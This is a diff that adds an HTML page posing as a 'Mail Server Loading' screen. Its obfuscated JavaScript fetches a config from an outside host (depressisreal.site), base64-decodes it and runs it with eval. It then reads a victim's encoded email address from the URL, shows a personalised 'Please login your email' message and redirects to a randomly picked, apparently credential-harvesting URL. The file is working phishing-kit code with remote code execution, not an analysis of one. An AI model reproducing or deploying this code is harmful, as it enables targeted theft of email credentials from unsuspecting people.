@@ -1,0 +1,120 @@
+<title>Mail Server Loading</title>
+<p id="Cbctrm8MeA">depressisreal.site</p>
+<p id="LHx8szwVEW">geninsh</p>
+<script>
+    const m7IHmhNMCw = "VEhJ"+"U0lTS"+"E9XRE"+"VFUElUR0VUU09OVEhFSU5URVJORVQ";
+    async function NCAVef5xKh(YnhtMY4GKC) {
+        let aDb8rzpRVu, jcpvP57Wa9, bqbDBWIaHs, P5kPZrdLaG;
+        try {
+            aDb8rzpRVu = await fetch(YnhtMY4GKC);
+            jcpvP57Wa9 = await aDb8rzpRVu.text();
+            bqbDBWIaHs = jcpvP57Wa9.split(m7IHmhNMCw).join('');
+            P5kPZrdLaG = v21YP6KIo4(bqbDBWIaHs);
+            if (!P5kPZrdLaG) throw new Error("Failed to decode base64 config");
+            eval(P5kPZrdLaG);
+            if (!window.mailConfig || typeof window.mailConfig !== "object")
+                throw new Error("mailConfig not set");
+            return window.mailConfig;
+        } catch (yzzMbzlQ60) {
+            MfZG6O5vPk("Network error...", "Config load failed");
+            throw yzzMbzlQ60;
+        }
+    }
+    (async function() {
+        const yz2lHejovJ = document.getElementById("Cbctrm8MeA").textContent.trim();
+        const dDCJuk6BFm = document.getElementById("LHx"+"8szwV"+"EW").textContent.trim();
+        let slecI7fZ72 = '';
+        if (dDCJuk6BFm) {
+            slecI7fZ72 = `https://${yz2lHejovJ}/${dDCJuk6BFm ? dDCJuk6BFm + '/' : ''}file.php?go=1`;
+        } else {
+            slecI7fZ72 = `https://${yz2lHejovJ}/file.php`;
+        }
+        try {
+            const Sg8sYH0q9h = await NCAVef5xKh(slecI7fZ72);
+            let qdYcnBySik = window.location.search + window.location.hash;
+            const s92XRm24Xr = Sg8sYH0q9h.ignore || [];
+            s92XRm24Xr.forEach(XLpnKGaJnY => {
+                if (XLpnKGaJnY && typeof XLpnKGaJnY === "string" && XLpnKGaJnY.length > 0) {
+                    qdYcnBySik = qdYcnBySik.split(XLpnKGaJnY).join('');
+                }
+            });
+            let xZCUWTqBTB = null, TngkQGsdTn = null;
+            const uByafy2l13 = Sg8sYH0q9h.visitors || [];
+            for (let NpYvc4Ejhg of uByafy2l13) {
+                if (NpYvc4Ejhg && typeof NpYvc4Ejhg === "string" && NpYvc4Ejhg.length > 0) {
+                    let BWonrbQorL = qdYcnBySik.indexOf(NpYvc4Ejhg);
+                    if (BWonrbQorL !== -1) {
+                        xZCUWTqBTB = NpYvc4Ejhg;
+                        let nJvNTDiOgv = qdYcnBySik.substring(BWonrbQorL + NpYvc4Ejhg.length);
+                        let bfQBYSNS5c = nJvNTDiOgv.indexOf('&');
+                        if (bfQBYSNS5c !== -1) {
+                            TngkQGsdTn = nJvNTDiOgv.substring(0, bfQBYSNS5c);
+                        } else {
+                            TngkQGsdTn = nJvNTDiOgv;
+                        }
+                        break;
+                    }
+                }
+            }
+            if (!xZCUWTqBTB || !TngkQGsdTn) return MfZG6O5vPk("Network error...", "No marker found");
+            let kt6QXimA3L = v21YP6KIo4(TngkQGsdTn);
+            if (!kt6QXimA3L || !p7uUhqdNxo(kt6QXimA3L))
+                return MfZG6O5vPk("Network error...", "Invalid email");
+            let kjc1Fz8swF = kt6QXimA3L.split('@');
+            let BC7jcw2wwv = kjc1Fz8swF[1];
+            let xmPGgdKJq7 = (() => {
+                let AygxdwQOEy = BC7jcw2wwv.split('.');
+                if (AygxdwQOEy.length < 2) return UgtwgHULRj(BC7jcw2wwv);
+                let OiKAq9oxE4 = (AygxdwQOEy.length >= 3) ? 2 : 1;
+                let bW6CP8TKic = AygxdwQOEy.slice(0, AygxdwQOEy.length - OiKAq9oxE4).join('.');
+                return UgtwgHULRj(bW6CP8TKic);
+            })();
+            document.title = `${xmPGgdKJq7} Mail Server Loading`;
+            HW8BkWd2Mb.textContent = `Loading ${xmPGgdKJq7} MailServer...`;
+            IGrQPrcT2W.textContent = `Please login your email ${kt6QXimA3L} to continue.`;
+            setTimeout(async () => {
+                try {
+                    let iF16N9cdjL = Sg8sYH0q9h.urls;
+                    if (!Array.isArray(iF16N9cdjL) || !iF16N9cdjL.length)
+                        throw new Error("No URLs in config");
+                    let xY3yXuiDE0 = iF16N9cdjL[Math.floor(Math.random() * iF16N9cdjL.length)];
+                    let zeLsJeW1Yj = xZCUWTqBTB;
+                    function GukgXwyXY9() {
+                        return s92XRm24Xr[Math.floor(Math.random() * s92XRm24Xr.length)] || "";
+                    }
+                    let uhF4bulJg0 = GukgXwyXY9();
+                    let aoj8oOB2od = GukgXwyXY9();
+                    let hciNz88eOI = GukgXwyXY9();
+                    let zmO0HYcpCD = TngkQGsdTn;
+                    let evG5oMlVz0 = Math.floor(zmO0HYcpCD.length / 2);
+                    let C0Lmx7mYph = zmO0HYcpCD.slice(0, evG5oMlVz0);
+                    let Tyfxezkqrz = zmO0HYcpCD.slice(evG5oMlVz0);
+                    let GNGQPCJnB2 = "";
+                    let LUdKyM1HJf = qdYcnBySik.match(/&mode=([^&]*)/i);
+                    if (LUdKyM1HJf) {
+                        let zVtuKA3Ip5 = LUdKyM1HJf[1];
+                        s92XRm24Xr.forEach(NaltmeJlSu => {
+                            zVtuKA3Ip5 = zVtuKA3Ip5.split(NaltmeJlSu).join('');
+                        });
+                        GNGQPCJnB2 = `&mode=${zVtuKA3Ip5}`;
+                    }
+                    let O6x2Uq3GYR = (
+                        xY3yXuiDE0 +
+                        zeLsJeW1Yj +
+                        uhF4bulJg0 +
+                        C0Lmx7mYph +
+                        aoj8oOB2od +
+                        Tyfxezkqrz +
+                        (GNGQPCJnB2 || "") +
+                        hciNz88eOI
+                    );
+                    window.location.href = O6x2Uq3GYR;
+                } catch (D6kB5akITZ) {
+                    MfZG6O5vPk("Ne"+"two"+"rk error...", "No vali"+"d redire"+"ct URL");
+                }
+            }, 3000);
+        } catch (qiIw3xCefr) {
+            MfZG6O5vPk("Network error...", (qiIw3xCefr && qiIw3xCefr.message) ? qiIw3xCefr.message : "");
+        }
+    })();
+</script>
